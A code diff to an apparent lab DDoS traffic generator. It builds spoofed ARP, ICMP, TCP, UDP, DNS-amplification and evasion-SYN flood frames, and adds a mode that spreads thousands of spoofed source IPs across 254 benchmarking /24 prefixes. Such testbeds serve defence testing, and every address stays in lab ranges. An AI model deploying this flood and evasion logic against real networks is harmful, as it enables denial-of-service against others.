@@ -70,6 +70,10 @@ _LIBC.sendmmsg.restype = ctypes.c_int
 # Reserved 192.168.10.0/24 octets excluding network(0), host(1), gateway(2), crowd(60..73), benign(100..107), bcast(255)
 SAFE_LAB_OCTETS = tuple(range(10, 60)) + tuple(range(120, 255))
 SAFE_LAB_IPS = tuple(f"192.168.10.{o}" for o in SAFE_LAB_OCTETS)
+# RFC 6890 / RFC 2544 benchmarking space (198.18.1.0/24 .. 198.18.254.0/24): 254 disjoint /24 prefixes
+# completely separate from benign 192.168.10.100..107 and DNS reflector 198.18.0.0/24.
+DISJOINT_SLASH24_NETS = tuple(range(1, 255))
+DISJOINT_DEFAULT_POOL_SIZE = 4096
 DNS_ZONE = b"\x03amp\x03lab\x04test\0"
 DNS_REFLECTOR_IPS = tuple(env.get_env_list("LAPIS_REFLECTOR_IPS", ("198.18.0.2", "198.18.0.6", "198.18.0.10", "198.18.0.14")))
 ALLOWED_VICTIM_IPS = (frames.VICTIM_IP, frames.GATEWAY_IP)
@@ -100,14 +104,41 @@ EPOCH_TACTICS = (
 )
 
 
-def validate_lab_ip_pool(ips):
-    """Ensure every candidate source IP stays strictly inside the isolated 192.168.10.0/24 lab pool."""
+def build_disjoint_ip_pool(count=DISJOINT_DEFAULT_POOL_SIZE):
+    """Build a deterministic pool of `count` unique IPs spread evenly across 254 disjoint /24 prefixes in 198.18.1..254.0/24."""
+    count = int(count)
+    max_ips = len(DISJOINT_SLASH24_NETS) * 254
+    if count < 1 or count > max_ips:
+        raise ValueError(f"disjoint pool size must be 1..{max_ips}")
+    ips = []
+    # Stride across all 254 /24 prefixes first so even small counts cover many disjoint /24s.
+    for host in range(1, 255):
+        for third in DISJOINT_SLASH24_NETS:
+            ips.append(f"198.18.{third}.{host}")
+            if len(ips) >= count:
+                return tuple(ips)
+    return tuple(ips)
+
+
+def validate_lab_ip_pool(ips, *, allow_disjoint_rfc2544=False):
+    """Ensure every candidate source IP stays strictly inside the isolated lab pool."""
     allowed = set(SAFE_LAB_IPS)
     out = []
     for ip in ips:
-        if ip not in allowed:
-            raise ValueError(f"source IP {ip!r} is outside SAFE_LAB_IPS (192.168.10.{SAFE_LAB_OCTETS[0]}..)")
-        out.append(ip)
+        if ip in allowed:
+            out.append(ip)
+            continue
+        if allow_disjoint_rfc2544:
+            parts = ip.split(".")
+            if len(parts) == 4 and parts[0] == "198" and parts[1] == "18":
+                try:
+                    c, d = int(parts[2]), int(parts[3])
+                    if 1 <= c <= 254 and 1 <= d <= 254:
+                        out.append(ip)
+                        continue
+                except ValueError:
+                    pass
+        raise ValueError(f"source IP {ip!r} is outside allowed isolated lab IP pool")
     if not out:
         raise ValueError("IP pool must not be empty")
     return tuple(out)
@@ -137,13 +168,14 @@ def _finalize_ipv4(buf, ttl, tos, ident, proto):
     struct.pack_into("!H", buf, 24, frames.checksum(buf[14:34]))
 
 
-def build_arp_frame(rng, src_mac_b, dst_mac_b, src_ip, profile):
+def build_arp_frame(rng, src_mac_b, dst_mac_b, src_ip, profile, *, tpa_pool=None):
     """Build a randomized ARP request/reply frame (60..128B) within the isolated lab subnet."""
     size = rng.randint(profile["arp_size_min"], profile["arp_size_max"])
     spoof = rng.random() < profile["arp_spoof_prob"]
     smac, sha = suite.mac_for_ip(src_ip, spoof_sha=spoof)
     op = 2 if rng.random() < profile["arp_reply_prob"] else 1
-    tpa = frames.GATEWAY_IP if rng.random() < 0.8 else rng.choice(profile["active_ips"])
+    tpa_choices = tpa_pool if tpa_pool else profile["active_ips"]
+    tpa = frames.GATEWAY_IP if rng.random() < 0.8 else rng.choice(tpa_choices)
     tha = dst_mac_b if op == 2 else bytes(6)
     body = struct.pack("!HHBBH6s4s6s4s", 1, 0x0800, 6, 4, op,
                        sha, socket.inet_aton(src_ip), tha, socket.inet_aton(tpa))
@@ -348,10 +380,11 @@ def sample_morph_profile(rng, ip_pool, *, morph_min_s=5.0, morph_max_s=10.0,
     tot = sum(raw_draws)
     class_weights = {c: round(w / tot, 4) for c, w in zip(classes, raw_draws)}
 
+    min_spread = min(256, len(ip_pool)) if len(ip_pool) >= 512 else 1
     if tactic == "high_churn_spread":
-        n_ips = rng.randint(max(1, len(ip_pool) // 2), len(ip_pool))
+        n_ips = rng.randint(max(min_spread, len(ip_pool) // 2), len(ip_pool))
     else:
-        n_ips = rng.randint(1, len(ip_pool))
+        n_ips = rng.randint(min_spread, len(ip_pool))
     active_ips = tuple(rng.sample(ip_pool, n_ips))
 
     if tactic == "small_pkt_pps_rush":
@@ -407,14 +440,15 @@ def sample_morph_profile(rng, ip_pool, *, morph_min_s=5.0, morph_max_s=10.0,
 def rotate_profile_ips(rng, profile, ip_pool, *, ip_rot_min_s=0.3, ip_rot_max_s=1.8):
     """Return a shallow copy of `profile` with a newly randomized active source-IP set and next rotation interval."""
     updated = dict(profile)
-    n_ips = rng.randint(1, len(ip_pool))
+    min_spread = min(256, len(ip_pool)) if len(ip_pool) >= 512 else 1
+    n_ips = rng.randint(min_spread, len(ip_pool))
     updated["active_ips"] = tuple(rng.sample(ip_pool, n_ips))
     updated["ip_rotate_s"] = round(rng.uniform(ip_rot_min_s, ip_rot_max_s), 3)
     return updated
 
 
 def build_raw_bank(rng, src_mac_b, dst_mac_b, profile, *, pool_size=4096, batch=64,
-                   dst_ip=frames.VICTIM_IP, include_dns_direct=False):
+                   dst_ip=frames.VICTIM_IP, include_dns_direct=False, ip_mode="shared24"):
     """Build an mmap-ready sendmmsg bank of randomized attack frames for fast lock-free TX."""
     if pool_size < batch or pool_size % batch != 0:
         raise ValueError("pool_size must be a positive multiple of batch")
@@ -423,6 +457,7 @@ def build_raw_bank(rng, src_mac_b, dst_mac_b, profile, *, pool_size=4096, batch=
     frames_out = []
     class_counts = {c: 0 for c in classes}
     active_ips = profile["active_ips"]
+    is_disjoint = (ip_mode == "disjoint")
 
     chosen = list(classes) + rng.choices(classes, weights=weights, k=pool_size - len(classes))
     rng.shuffle(chosen)
@@ -430,7 +465,11 @@ def build_raw_bank(rng, src_mac_b, dst_mac_b, profile, *, pool_size=4096, batch=
     evasion_syn_cnt = 0
     for cls_name in chosen:
         if cls_name == "arp":
-            pkt = build_arp_frame(rng, src_mac_b, dst_mac_b, rng.choice(active_ips), profile)
+            arp_src = rng.choice(SAFE_LAB_IPS) if is_disjoint else rng.choice(active_ips)
+            pkt = build_arp_frame(
+                rng, src_mac_b, dst_mac_b, arp_src, profile,
+                tpa_pool=SAFE_LAB_IPS if is_disjoint else active_ips,
+            )
         elif cls_name == "icmp":
             pkt = build_icmp_frame(rng, src_mac_b, dst_mac_b, rng.choice(active_ips), profile, dst_ip=dst_ip)
         elif cls_name == "tcp":
@@ -442,7 +481,8 @@ def build_raw_bank(rng, src_mac_b, dst_mac_b, profile, *, pool_size=4096, batch=
         elif cls_name == "udp":
             pkt = build_udp_frame(rng, src_mac_b, dst_mac_b, rng.choice(active_ips), profile, dst_ip=dst_ip)
         else:
-            pkt = build_dns_response_frame(rng, src_mac_b, dst_mac_b, rng.choice(DNS_REFLECTOR_IPS), profile, dst_ip=dst_ip)
+            dns_src = rng.choice(active_ips) if is_disjoint else rng.choice(DNS_REFLECTOR_IPS)
+            pkt = build_dns_response_frame(rng, src_mac_b, dst_mac_b, dns_src, profile, dst_ip=dst_ip)
         frames_out.append(pkt)
         class_counts[cls_name] += 1
 
@@ -583,7 +623,14 @@ def run_multi_attack(args):
     src_mac_b = frames.mac_bytes(src_mac_str)
     dst_mac_b = frames.mac_bytes(args.dst_mac)
     dst_ip = validate_victim_ip(args.dst_ip)
-    ip_pool = validate_lab_ip_pool(args.ip_pool.split(",")) if args.ip_pool else SAFE_LAB_IPS
+    ip_mode = getattr(args, "ip_mode", "shared24") or "shared24"
+    if args.ip_pool:
+        ip_pool = validate_lab_ip_pool(args.ip_pool.split(","), allow_disjoint_rfc2544=(ip_mode == "disjoint"))
+    elif ip_mode == "disjoint":
+        ip_pool = build_disjoint_ip_pool(getattr(args, "disjoint_ips", DISJOINT_DEFAULT_POOL_SIZE))
+    else:
+        ip_pool = SAFE_LAB_IPS
+    pool_slash24s = len({".".join(ip.split(".")[:3]) for ip in ip_pool})
 
     reflectors = _discover_reflectors()
     if args.require_dns and not reflectors:
@@ -606,6 +653,7 @@ def run_multi_attack(args):
         rng, src_mac_b, dst_mac_b, cur_profile,
         pool_size=args.pool_size, batch=args.batch,
         dst_ip=dst_ip, include_dns_direct=use_dns_direct,
+        ip_mode=ip_mode,
     )
 
     morph_mode = args.morph_mode
@@ -655,6 +703,7 @@ def run_multi_attack(args):
                         morph_rng, src_mac_b, dst_mac_b, prof,
                         pool_size=args.pool_size, batch=args.batch,
                         dst_ip=dst_ip, include_dns_direct=use_dns_direct,
+                        ip_mode=ip_mode,
                     )
                     next_morph_pkt = threshold + max(1, int(round(prof["duration_s"] * args.pps)))
                     next_rot_pkt = threshold + max(1, int(round(prof["ip_rotate_s"] * args.pps)))
@@ -668,6 +717,7 @@ def run_multi_attack(args):
                         morph_rng, src_mac_b, dst_mac_b, prof,
                         pool_size=args.pool_size, batch=args.batch,
                         dst_ip=dst_ip, include_dns_direct=use_dns_direct,
+                        ip_mode=ip_mode,
                     )
                     next_rot_pkt = threshold + max(1, int(round(prof["ip_rotate_s"] * args.pps)))
                     ev_name = "ip_rotate"
@@ -705,6 +755,7 @@ def run_multi_attack(args):
                     morph_rng, src_mac_b, dst_mac_b, prof,
                     pool_size=args.pool_size, batch=args.batch,
                     dst_ip=dst_ip, include_dns_direct=use_dns_direct,
+                    ip_mode=ip_mode,
                 )
                 next_morph = now + prof["duration_s"]
                 next_ip_rot = now + prof["ip_rotate_s"]
@@ -718,6 +769,7 @@ def run_multi_attack(args):
                     morph_rng, src_mac_b, dst_mac_b, prof,
                     pool_size=args.pool_size, batch=args.batch,
                     dst_ip=dst_ip, include_dns_direct=use_dns_direct,
+                    ip_mode=ip_mode,
                 )
                 next_ip_rot = now + prof["ip_rotate_s"]
                 ev_name = "ip_rotate"
@@ -828,6 +880,9 @@ def run_multi_attack(args):
         hist_snap = list(epoch_history)
     report = {
         "mode": "multi_attack_adaptive_random",
+        "ip_mode": ip_mode,
+        "unique_pool_ips": len(ip_pool),
+        "unique_pool_slash24s": pool_slash24s,
         "seed": run_seed,
         "morph_mode": morph_mode,
         "iface": args.iface,
@@ -886,7 +941,11 @@ def build_parser():
     p.add_argument("--morph-mode", choices=("auto", "packets", "wall"), default="auto",
                    help="Trigger morph/IP-rotation by deterministic packet budget (auto when --pps > 0) or wall clock")
     p.add_argument("--no-jitter", action="store_true", help="Disable inter-batch timing jitter in paced mode")
-    p.add_argument("--ip-pool", default=None, help="Optional comma-separated subset of 192.168.10.x safe lab IPs")
+    p.add_argument("--ip-mode", choices=("shared24", "disjoint"), default="shared24",
+                   help="Source IP topology: shared24 (legacy 192.168.10.x) or disjoint (RFC 6890/2544 198.18.1..254.x)")
+    p.add_argument("--disjoint-ips", type=int, default=DISJOINT_DEFAULT_POOL_SIZE,
+                   help="Unique spoofed source IPs in disjoint mode (spread across 254 /24 prefixes, default 4096)")
+    p.add_argument("--ip-pool", default=None, help="Optional comma-separated subset of allowed lab IPs")
     p.add_argument("--no-dns", action="store_true", help="Disable concurrent ddr*h DNS reflector queries")
     p.add_argument("--dns-direct", action="store_true", help="Send direct randomized DNS amplification responses (QR=1, sport=53) inside raw bank")
     p.add_argument("--include-evasion", action="store_true", help="Include RFC 9293 SYN+payload & IPv4 NOP-option evasion SYNs in TCP attack bank")
